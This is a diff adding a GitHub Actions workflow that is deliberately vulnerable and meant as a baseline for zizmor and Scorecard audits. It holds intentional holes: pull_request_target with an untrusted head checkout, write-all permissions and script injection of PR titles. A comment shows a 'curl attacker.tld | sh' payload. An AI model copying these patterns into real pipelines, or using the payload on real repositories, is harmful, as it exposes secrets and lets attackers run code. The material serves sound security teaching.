@@ -1,0 +1,70 @@
+# ==============================================================================
+# WARNING: DELIBERATELY VULNERABLE WORKFLOW — FOR SECURITY LAB AUDIT ONLY
+# ==============================================================================
+# This workflow intentionally contains common GitHub Actions anti-patterns
+# detected by `zizmor` and `OpenSSF Scorecard`:
+#   1. Excessive permissions (`write-all`)
+#   2. Dangerous trigger (`pull_request_target` + untrusted PR head checkout)
+#   3. Template / script injection via `${{ github.event.* }}` in `run:`
+#   4. Unpinned third-party actions (mutable `@v4` / `@v5` tags)
+#   5. Persisted git credentials (`persist-credentials` defaults to `true`)
+#   6. Unconstrained runner execution (missing `timeout-minutes`)
+# ==============================================================================
+
+name: Insecure CI (Audit Baseline)
+
+on:
+  # VULNERABILITY (dangerous-triggers / Dangerous-Workflow):
+  # `pull_request_target` runs in the context of the base repository with
+  # access to repository secrets and a write-capable GITHUB_TOKEN.
+  pull_request_target:
+    branches: [main]
+  push:
+    branches: [main]
+
+# VULNERABILITY (excessive-permissions / Token-Permissions):
+# Grants full read/write scopes across every permission to all jobs.
+permissions: write-all
+
+jobs:
+  build-and-test:
+    runs-on: ubuntu-latest
+    steps:
+      # VULNERABILITY (unpinned-uses / Pinned-Dependencies):
+      # Mutable tag `@v4` can be repointed if upstream is compromised.
+      # VULNERABILITY (artipacker / persist-credentials):
+      # Default `persist-credentials: true` leaves GITHUB_TOKEN in `.git/config`.
+      # VULNERABILITY (dangerous-triggers):
+      # Checking out `github.event.pull_request.head.sha` inside
+      # `pull_request_target` executes untrusted fork code with base secrets.
+      - name: Checkout untrusted PR head
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      # VULNERABILITY (unpinned-uses / Pinned-Dependencies):
+      - name: Set up Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+
+      # VULNERABILITY (template-injection / Dangerous-Workflow):
+      # Untrusted PR title and branch name are interpolated directly into bash.
+      # A PR titled `$(curl attacker.tld | sh)` executes arbitrary commands.
+      - name: Log PR metadata (Unsafe)
+        run: |
+          echo "Building PR: ${{ github.event.pull_request.title }}"
+          echo "Source branch: ${{ github.head_ref }}"
+
+      - name: Install dependencies and run tests
+        run: |
+          python -m pip install -r requirements.txt
+          ruff check .
+          python -m pytest -v
+
+      # VULNERABILITY (unpinned-uses / Pinned-Dependencies):
+      - name: Upload build artifacts
+        uses: actions/upload-artifact@v4
+        with:
+          name: insecure-test-logs
+          path: app/
